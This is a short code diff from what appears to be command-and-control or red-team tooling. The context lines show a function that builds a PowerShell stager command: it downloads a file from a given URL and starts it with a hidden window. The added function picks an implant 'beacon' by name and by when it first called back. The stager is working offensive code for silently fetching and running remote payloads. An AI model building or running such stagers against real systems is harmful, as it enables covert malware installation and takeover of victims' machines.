@@ -17,3 +17,10 @@ def build_stager_cmd(os_: str, url: str, name: str) -> str:
                 f"\"Invoke-WebRequest -UseBasicParsing {url} -OutFile '{p}'; "
                 f"Start-Process -WindowStyle Hidden '{p}'\"")
     raise ValueError(f"unknown os: {os_}")
+
+
+def pick_beacon(items, name, run_start):
+    for it in items:
+        if getattr(it, "name", None) == name and getattr(it, "first_contact", 0) >= run_start:
+            return it
+    return None
